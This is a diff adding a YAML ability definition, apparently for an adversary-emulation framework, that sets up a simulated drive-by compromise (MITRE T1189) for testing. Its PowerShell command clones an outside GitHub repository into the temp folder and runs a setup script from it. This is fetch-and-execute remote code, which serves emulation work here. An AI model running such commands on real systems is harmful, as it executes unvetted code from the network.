@@ -1,0 +1,14 @@
+id: req-t1189
+name: T1189 Drive-by Compromise Setup
+description: Generates a simulated proxy log demonstrating a drive-by compromise via a malicious ad network.
+tactic: initial-access
+technique_id: T1189
+technique_name: Drive-by Compromise
+sub_technique: 
+tag: mitre
+executors:
+- name: psh
+  platform: windows
+  command: if(Test-Path "$env:TEMP\IA_Repo"){Remove-Item -Recurse -Force "$env:TEMP\IA_Repo"}; git clone https://github.com/hacktifytechnologies/Initial-Access.git "$env:TEMP\IA_Repo"; & "$env:TEMP\IA_Repo\T1189-Drive-by_Compromise\setup.ps1"
+  payloads: []
+  parsers: []
